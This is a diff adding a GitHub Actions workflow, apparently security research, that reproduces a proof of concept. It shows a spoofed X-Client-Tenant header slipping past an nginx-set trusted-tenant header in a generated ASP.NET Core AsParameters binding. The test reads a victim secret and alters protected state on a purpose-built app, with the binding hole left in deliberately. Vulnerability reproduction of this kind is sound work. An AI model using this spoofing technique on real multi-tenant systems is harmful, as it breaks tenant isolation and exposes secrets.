@@ -1,0 +1,108 @@
+name: RDG AsParameters proxy PRN validation
+on:
+  push:
+    branches: [research/rdg-asparams-proxy-prn-20261211]
+    paths: [.github/workflows/rdg-asparameters-proxy-prn.yml]
+  workflow_dispatch:
+permissions: {contents: read}
+jobs:
+  validate:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 25
+    env: {DOTNET_NOLOGO: "1", DOTNET_CLI_TELEMETRY_OPTOUT: "1", PT: "proxy-internal-v1"}
+    steps:
+      - uses: actions/setup-dotnet@v4
+        with: {dotnet-version: 11.0.101}
+      - name: Build exact generated/runtime variants
+        shell: bash
+        run: |
+          set -euo pipefail; mkdir -p w e n/{body,proxy,fastcgi,uwsgi,scgi}
+          cat > w/a.csproj <<'EOF'
+          <Project Sdk="Microsoft.NET.Sdk.Web"><PropertyGroup><TargetFramework>net11.0</TargetFramework><ImplicitUsings>enable</ImplicitUsings><Nullable>enable</Nullable><EnableRequestDelegateGenerator Condition="'$(R)'=='1'">true</EnableRequestDelegateGenerator><EmitCompilerGeneratedFiles Condition="'$(R)'=='1'">true</EmitCompilerGeneratedFiles><DefineConstants Condition="'$(R)'=='1'">$(DefineConstants);GEN</DefineConstants><DefaultItemExcludes>$(DefaultItemExcludes);obj/**;bin/**</DefaultItemExcludes></PropertyGroup></Project>
+          EOF
+          cat > w/Program.cs <<'EOF'
+          using System.Collections.Concurrent;
+          using Microsoft.AspNetCore.Mvc;
+          var b=WebApplication.CreateBuilder(args); b.Logging.ClearProviders(); b.Logging.AddSimpleConsole(o=>o.SingleLine=true); b.Services.AddSingleton<S>(); var a=b.Build(); var pt=Environment.GetEnvironmentVariable("PT")!;
+          a.Use(async(c,n)=>{if(c.Request.Path!="/health"&&c.Request.Headers["X-Proxy"].ToString()!=pt){Console.WriteLine($"DIRECT_DENY mode={M()} id={Environment.GetEnvironmentVariable("ID")}");c.Response.StatusCode=403;return;}await n();});
+          a.MapGet("/health",(S s)=>Results.Json(new{mode=M(),s.Id,pid=Environment.ProcessId,victim=s.V,keys=s.D[s.V].K.Count,state=s.D[s.V].State}));
+          a.MapGet("/boundary",(HttpContext c)=>Results.Json(new{proxy=c.Request.Headers["X-Proxy"].ToString(),trusted=c.Request.Headers["X-Trusted-Tenant"].ToString(),client=c.Request.Headers["X-Client-Tenant"].ToString()}));
+          a.MapGet("/control/{t}",(string t,HttpContext c,S s)=>{var x=c.Request.Headers["X-Trusted-Tenant"].ToString();Console.WriteLine($"CONTROL mode={M()} id={s.Id} trusted={x} requested={t}");if(t!=x)return (IResult)Results.StatusCode(403);return Results.Json(new{tenant=t});});
+          a.MapGet("/victim",([AsParameters] P p,HttpContext c,S s)=>{Console.WriteLine($"READ mode={M()} id={s.Id} trusted={c.Request.Headers["X-Trusted-Tenant"]} client={c.Request.Headers["X-Client-Tenant"]} bound={p.T}");if(p.T!=s.V)return Results.StatusCode(403);return Results.Json(new{tenant=s.V,secret=s.D[s.V].Secret,state=s.D[s.V].State});});
+          a.MapPost("/key",([AsParameters] P p,HttpContext c,S s)=>{Console.WriteLine($"KEY_ROUTE mode={M()} id={s.Id} trusted={c.Request.Headers["X-Trusted-Tenant"]} client={c.Request.Headers["X-Client-Tenant"]} bound={p.T}");if(p.T!=s.V)return Results.StatusCode(403);var k=$"{s.Id}-{Guid.NewGuid():N}";s.D[s.V].K[k]=0;Console.WriteLine($"KEY_CREATED mode={M()} id={s.Id} key={k}");return Results.Json(new{key=k});});
+          a.MapGet("/secret",(HttpContext c,S s)=>{var k=c.Request.Headers["X-Key"].ToString();if(!s.D[s.V].K.ContainsKey(k))return (IResult)Results.StatusCode(403);return Results.Json(new{secret=s.D[s.V].Secret,state=s.D[s.V].State});});
+          a.MapPost("/mode",(string v,HttpContext c,S s)=>{var k=c.Request.Headers["X-Key"].ToString();if(!s.D[s.V].K.ContainsKey(k))return Results.StatusCode(403);s.D[s.V].State=v;return Results.Json(new{state=v});});
+          a.Run();
+          static string M(){
+          #if GEN
+          return "generated";
+          #else
+          return "runtime";
+          #endif
+          }
+          public readonly record struct P([property:FromHeader(Name="X-Client-Tenant")][FromHeader(Name="X-Trusted-Tenant")]string T);
+          sealed class S{public string Id{get;}=Environment.GetEnvironmentVariable("ID")!;public string A=>$"attacker-{Id}";public string V=>$"platform-{Id}";public Dictionary<string,R> D{get;} public S(){D=new(){{A,new($"public-{Id}","normal")},{V,new($"{Id}-recovery-master","enforced")}};}}
+          sealed class R(string secret,string state){public string Secret{get;}=secret;public string State{get;set;}=state;public ConcurrentDictionary<string,byte>K{get;}=new();}
+          EOF
+          cp w/Program.cs e/Program.cs; dotnet --info > e/dotnet-info.txt
+          dotnet build w/a.csproj -c Release -p:R=1 -p:BaseIntermediateOutputPath=obj/g/ -o w/g --nologo | tee e/build-g.log
+          dotnet build w/a.csproj -c Release -p:R=0 -p:BaseIntermediateOutputPath=obj/r/ -o w/r --nologo | tee e/build-r.log
+          find w/obj/g -name '*.g.cs' -type f -print0|xargs -0 grep -nH -E 'X-Client-Tenant|X-Trusted-Tenant' > e/generated-binding.txt || true
+      - name: Start applications and real proxy boundary
+        shell: bash
+        run: |
+          set -euo pipefail
+          start(){ local m=$1 i=$2 p=$3; ID=$i PT=$PT ASPNETCORE_URLS=http://127.0.0.1:$p dotnet w/$m/a.dll >e/$m-$i.log 2>&1 & echo $! >e/$m-$i.pid; }
+          start g alpha 6200; start g beta 6300; start r alpha 6400; start r beta 6500
+          for p in 6200 6300 6400 6500; do for _ in $(seq 1 90);do curl -fsS 127.0.0.1:$p/health>/dev/null&&break;sleep 1;done;curl -fsS 127.0.0.1:$p/health;done >e/start-health.jsonl
+          command -v nginx>/dev/null||{ sudo apt-get update -qq;sudo apt-get install -y -qq nginx; }
+          R=$PWD; cat >n/nginx.conf <<EOF
+          worker_processes 1; pid /tmp/rdg-prn.pid; events{worker_connections 128;} http{
+          access_log $R/e/nginx-access.log; error_log $R/e/nginx-error.log info;
+          client_body_temp_path $R/n/body; proxy_temp_path $R/n/proxy; fastcgi_temp_path $R/n/fastcgi; uwsgi_temp_path $R/n/uwsgi; scgi_temp_path $R/n/scgi;
+          server{listen 127.0.0.1:7200;location /{proxy_set_header X-Proxy "$PT";proxy_set_header X-Trusted-Tenant attacker-alpha;proxy_set_header X-Client-Tenant \$http_x_client_tenant;proxy_pass http://127.0.0.1:6200;}}
+          server{listen 127.0.0.1:7300;location /{proxy_set_header X-Proxy "$PT";proxy_set_header X-Trusted-Tenant attacker-beta;proxy_set_header X-Client-Tenant \$http_x_client_tenant;proxy_pass http://127.0.0.1:6300;}}
+          server{listen 127.0.0.1:7400;location /{proxy_set_header X-Proxy "$PT";proxy_set_header X-Trusted-Tenant attacker-alpha;proxy_set_header X-Client-Tenant \$http_x_client_tenant;proxy_pass http://127.0.0.1:6400;}}
+          server{listen 127.0.0.1:7500;location /{proxy_set_header X-Proxy "$PT";proxy_set_header X-Trusted-Tenant attacker-beta;proxy_set_header X-Client-Tenant \$http_x_client_tenant;proxy_pass http://127.0.0.1:6500;}}}
+          EOF
+          cp n/nginx.conf e/; nginx -t -c $PWD/n/nginx.conf; nginx -c $PWD/n/nginx.conf
+          for p in 7200 7300 7400 7500;do for _ in $(seq 1 30);do curl -fsS 127.0.0.1:$p/boundary>/dev/null&&break;sleep 1;done;curl -fsS 127.0.0.1:$p/boundary>/dev/null;done
+      - name: Execute and verify
+        shell: bash
+        run: |
+          set -euo pipefail; st(){ local f=$1;shift;curl -sS -o e/$f -w '%{http_code}' "$@"; }
+          test "$(st direct -H 'X-Client-Tenant: platform-alpha' 127.0.0.1:6200/victim)" = 403
+          curl -fsS -H 'X-Proxy: spoof' -H 'X-Trusted-Tenant: platform-alpha' -H 'X-Client-Tenant: platform-alpha' 127.0.0.1:7200/boundary >e/boundary.json
+          python3 - <<'PY'
+          import json
+          x=json.load(open('e/boundary.json'));assert x=={'proxy':'proxy-internal-v1','trusted':'attacker-alpha','client':'platform-alpha'},x
+          PY
+          test "$(st control -H 'X-Client-Tenant: platform-alpha' 127.0.0.1:7200/control/platform-alpha)" = 403
+          for i in alpha beta;do if [ "$i" = alpha ];then gp=7200;rp=7400;else gp=7300;rp=7500;fi; test "$(st g-read-$i -H "X-Client-Tenant: platform-$i" 127.0.0.1:$gp/victim)" = 200; test "$(st r-read-$i -H "X-Client-Tenant: platform-$i" 127.0.0.1:$rp/victim)" = 403; grep -q "$i-recovery-master" e/g-read-$i; test "$(st g-key-$i -X POST -H "X-Client-Tenant: platform-$i" 127.0.0.1:$gp/key)" = 200; test "$(st r-key-$i -X POST -H "X-Client-Tenant: platform-$i" 127.0.0.1:$rp/key)" = 403;done
+          ak=$(python3 -c "import json;print(json.load(open('e/g-key-alpha'))['key'])");bk=$(python3 -c "import json;print(json.load(open('e/g-key-beta'))['key'])");printf '%s\n' "$ak" >e/alpha-key;printf '%s\n' "$bk" >e/beta-key
+          curl -fsS -H "X-Key:$ak" 127.0.0.1:7200/secret >e/fresh-alpha;curl -fsS -X POST -H "X-Key:$ak" '127.0.0.1:7200/mode?v=disabled-alpha' >e/write-alpha
+          curl -fsS -H "X-Key:$bk" 127.0.0.1:7300/secret >e/fresh-beta;curl -fsS -X POST -H "X-Key:$bk" '127.0.0.1:7300/mode?v=disabled-beta' >e/write-beta
+          grep -q alpha-recovery-master e/fresh-alpha;grep -q disabled-alpha e/write-alpha;grep -q beta-recovery-master e/fresh-beta;grep -q disabled-beta e/write-beta
+          test "$(st cross-a -H "X-Key:$ak" 127.0.0.1:7300/secret)" = 403;test "$(st cross-b -H "X-Key:$bk" 127.0.0.1:7200/secret)" = 403
+          grep -q 'READ mode=generated id=alpha trusted=attacker-alpha client=platform-alpha bound=platform-alpha' e/g-alpha.log
+          grep -q 'READ mode=runtime id=alpha trusted=attacker-alpha client=platform-alpha bound=attacker-alpha' e/r-alpha.log
+          cat >e/RESULT.txt <<'EOF'
+          RESULT=PASS
+          BASELINE=CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N 8.1 R4
+          OBSERVATION=Exact .NET 11.0.1 RDG path crossed a real Nginx overwrite boundary with no application login or cookie; runtime control remained bound to proxy-derived tenant.
+          NEW_CAPABILITY=Fresh key-only context read the victim recovery secret and changed protected state in two isolated generated instances.
+          LIMITATION=This proves technical feasibility, not prevalence of a real deployment exposing such a public low-trust ingress. PR:N is not promoted without product/deployment evidence.
+          DISPOSITION=CONTINUE_NO_METRIC_CHANGE
+          EOF
+          sha256sum e/* >e/SHA256SUMS;tar -czf rdg-proxy-prn-evidence.tgz e;sha256sum rdg-proxy-prn-evidence.tgz >rdg-proxy-prn-evidence.tgz.sha256
+      - uses: actions/upload-artifact@v4
+        with:
+          name: rdg-proxy-prn-evidence
+          path: |
+            rdg-proxy-prn-evidence.tgz
+            rdg-proxy-prn-evidence.tgz.sha256
+          if-no-files-found: error
+          retention-days: 14
+      - if: always()
+        shell: bash
+        run: set +e; nginx -s stop -c $PWD/n/nginx.conf; xargs -r kill < <(cat e/*.pid 2>/dev/null)
